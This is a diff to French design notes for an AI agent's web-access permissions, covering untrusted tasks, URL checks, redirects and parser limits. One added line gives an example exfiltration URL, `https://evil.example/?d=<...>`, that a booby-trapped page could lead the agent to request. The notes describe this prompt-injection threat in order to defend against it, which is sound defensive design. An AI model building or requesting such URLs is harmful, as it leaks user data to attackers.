@@ -52,6 +52,20 @@ JavaScript ; Google demande JavaScript. Ils restent dans la liste, en repli.
 - Une lecture : permise par défaut. Mais elle sort de la machine, donc une
   tâche **privée** demande (case `private.network`, Balanced : demander),
   et privée + non fiable est refusée (`both.network`, Balanced).
+- Une tâche non fiable (elle a lu le Web ou un autre contenu qu'on n'a
+  pas écrit) lit sans demander les adresses que `web_search` et `web_read`
+  lui ont rendues (`Task::web_links`, en mémoire). Une adresse que l'agent
+  compose lui-même passe par la case `untrusted.network` (Balanced :
+  demander) : une page piégée pourrait lui faire écrire
+  `https://evil.example/?d=<ce qu'il sait>`, et un GET est une sortie.
+- L'hôte du droit est celui que `hubio-webd` lit : une seule analyse de
+  l'adresse (WHATWG, `web_address`), adresse normalisée envoyée telle
+  quelle. `hubio-webd` ne suit une redirection que sur le même site (au
+  `www.` près) ; sinon il rend `moved_to`, et l'agent rappelle `web_read`
+  (vérifié à son tour). Jamais de https vers http.
+- Une instance SearXNG locale est permise, mais pas là où elle redirige.
+- Une page trop imbriquée (plus de 4 000 niveaux estimés) n'est pas
+  analysée : le parseur HTML est quadratique en profondeur.
 - Tout ce qui revient est **non fiable** : le cœur étiquette la tâche
   (source « a Web search » ou « the Web (hôte) »), en plus de l'étiquette
   que rend l'outil. Les règles des tâches non fiables s'appliquent ensuite
